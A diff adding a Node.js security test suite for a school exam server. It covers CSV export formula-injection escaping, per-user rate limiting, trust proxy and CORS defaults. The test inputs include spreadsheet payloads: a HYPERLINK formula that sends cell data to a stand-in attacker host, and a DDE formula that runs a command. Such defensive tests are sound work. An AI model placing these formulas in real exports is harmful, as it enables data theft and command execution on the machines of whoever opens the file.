@@ -1,0 +1,125 @@
+/**
+ * 這一組守的是幾個「壞掉也不會有人發現」的設定與輸出問題：
+ *
+ *   1. CSV 匯出的公式注入 —— 學生的姓名／學校是自己填的，若原樣寫進 CSV，
+ *      老師用 Excel 打開就可能執行一條公式。
+ *   2. 限流的計數單位 —— 要算在「人」頭上，不能算在 IP 上，
+ *      否則一整班共用學校同一個對外 IP，同時考試就會互相擠爆。
+ *   3. trust proxy —— 沒設的話 req.ip 對所有人都一樣，
+ *      上面那條限流和教材存取紀錄的來源 IP 都會失準。
+ *   4. CORS 的預設值 —— 沒設 FRONTEND_ORIGIN 時不可以反射任何來源。
+ */
+import { test } from 'node:test';
+import assert from 'node:assert/strict';
+import path from 'path';
+import { createRequire } from 'module';
+import { fileURLToPath } from 'url';
+import fs from 'fs';
+
+const ROOT = path.join(path.dirname(fileURLToPath(import.meta.url)), '..', '..');
+const req = createRequire(path.join(ROOT, 'server', 'package.json'));
+const express = req('express');
+process.env.JWT_SECRET ||= 'test-secret-not-used-for-anything-real';
+
+const { csvCell, csvRow } = await import(path.join(ROOT, 'server/src/csv.js'));
+const { setPoolForTests } = await import(path.join(ROOT, 'server/src/db.js'));
+
+// ---------------------------------------------------------------- CSV 公式注入
+
+test('CSV：以公式字元開頭的值會被擋成純文字', () => {
+  for (const evil of ['=1+1', '+1+1', '-1+1', '@SUM(A1)', '\tfoo', '\rfoo',
+                      '=HYPERLINK("http://x/?d="&A1,"點我")', '=cmd|\'/c calc\'!A1']) {
+    const cell = csvCell(evil);
+    const inner = cell.replace(/^"|"$/g, '');
+    assert.ok(!/^[=+\-@\t\r]/.test(inner),
+      `「${evil}」處理後仍以公式字元開頭：${cell}`);
+  }
+});
+
+test('CSV：正常的姓名、校名、數字不會被動到', () => {
+  for (const ok of ['王小明', '陳-怡君', '興安國中', '七年一班', 'a@x.com', '100', '0', '80.5']) {
+    assert.equal(csvCell(ok), ok, `「${ok}」不應該被改寫`);
+  }
+  // 只有「開頭」是公式字元才處理；夾在中間的減號、@ 不算
+  assert.equal(csvCell('李大 = 小明'), '李大 = 小明');
+});
+
+test('CSV：引號與逗號照樣要正確跳脫', () => {
+  assert.equal(csvCell('a,b'), '"a,b"');
+  assert.equal(csvCell('say "hi"'), '"say ""hi"""');
+  assert.equal(csvCell(null), '');
+  assert.equal(csvCell(undefined), '');
+  assert.equal(csvRow(['a,b', '=1', 'c']), '"a,b",\'=1,c');
+});
+
+test('CSV：成績匯出整條路徑擋得住（跑真的路由）', async () => {
+  const evil = '=HYPERLINK("http://attacker.example/?d="&A1,"點我")';
+  setPoolForTests({ query: async () => [[{
+    id: '1', user_id: '1', name: evil, school: '@cmd', class_name: '七年一班',
+    email: 'a@x.com', lang: 'python', chapter: null, total_questions: 25,
+    correct_count: 20, score: 80, duration_sec: 600,
+    submitted_at: new Date('2026-12-03T06:06:00Z'),
+  }]] });
+  process.env.ADMIN_EMAILS = 't@x.com';
+  const adminRoutes = (await import(path.join(ROOT, 'server/src/routes/admin.js'))).default;
+  const app = express();
+  app.use((r, _s, n) => { r.user = { id: '1', email: 't@x.com', role: 'admin' }; n(); });
+  app.use('/api/admin', adminRoutes);
+  const srv = app.listen(0);
+  try {
+    const port = srv.address().port;
+    // 用原始位元組看 BOM：fetch 的 .text() 會依編碼規格把開頭的 BOM 吃掉，
+    // 檢查解碼後的字串會誤判成「沒有 BOM」。
+    const raw = Buffer.from(await fetch(`http://127.0.0.1:${port}/api/admin/scores.csv`)
+      .then(r => r.arrayBuffer()));
+    assert.deepEqual([...raw.subarray(0, 3)], [0xEF, 0xBB, 0xBF],
+      'CSV 開頭要有 UTF-8 BOM，否則 Excel 看中文是亂碼');
+    const csv = raw.toString('utf8').replace(/^\uFEFF/, '');
+    for (const line of csv.split('\r\n').slice(1).filter(Boolean)) {
+      for (const cell of line.split(',')) {
+        assert.ok(!/^[=+\-@\t\r]/.test(cell.replace(/^"|"$/g, '')),
+          `這一格 Excel 會當公式執行：${cell}`);
+      }
+    }
+  } finally { srv.close(); }
+});
+
+// ------------------------------------------------------- 伺服器設定（讀原始碼確認）
+
+const indexSrc = fs.readFileSync(path.join(ROOT, 'server/src/index.js'), 'utf8');
+
+test('設定：有開 trust proxy，req.ip 才會是學生真正的 IP', () => {
+  assert.match(indexSrc, /app\.set\(\s*['"]trust proxy['"]\s*,\s*1\s*\)/,
+    'Render 在前面有一層代理，沒設 trust proxy 的話 req.ip 對所有人都一樣');
+});
+
+test('設定：限流算在「人」頭上，不是算在 IP 上', () => {
+  assert.match(indexSrc, /const byUser\s*=\s*req\s*=>\s*\(?\s*req\.user/,
+    '要有 byUser 這個以使用者為單位的計數 key');
+  assert.match(indexSrc, /key\s*=\s*byUser/, 'rateLimit 的預設 key 應該是 byUser');
+  // 考試與後台不可以寫死用 IP
+  for (const route of ['/api/exam', '/api/admin']) {
+    const line = indexSrc.split('\n').find(l => l.includes(`app.use('${route}'`));
+    assert.ok(line, `找不到 ${route} 的掛載`);
+    assert.ok(!/key:\s*req\s*=>\s*['"]?ip/.test(line),
+      `${route} 不該用 IP 當限流單位：一整班共用一個學校 IP`);
+  }
+});
+
+test('設定：/api/auth 的額度容得下一整班同時登入', () => {
+  const line = indexSrc.split('\n').find(l => l.includes("app.use('/api/auth'"));
+  const max = Number(/max:\s*(\d+)/.exec(line)?.[1]);
+  assert.ok(max >= 120, `登入限流 max=${max}，四十人的班級每人約 3 個請求就會塞爆`);
+});
+
+test('設定：沒設 FRONTEND_ORIGIN 時不可以反射任何來源', () => {
+  assert.doesNotMatch(indexSrc, /origin:\s*process\.env\.FRONTEND_ORIGIN\s*\|\|\s*true/,
+    '`|| true` 等於放行任何網站帶著使用者 cookie 來讀 API');
+  assert.match(indexSrc, /if\s*\(\s*FRONTEND_ORIGIN\s*\)/,
+    '應該改成「有設才開 CORS，沒設就只允許同源」');
+});
+
+test('設定：會戳資料庫的 /api/health/deep 有限流', () => {
+  const line = indexSrc.split('\n').find(l => l.includes("'/api/health/deep'"));
+  assert.match(line, /rateLimit\(/, '這條路沒有限流的話，任何人都能一直戳資料庫');
+});
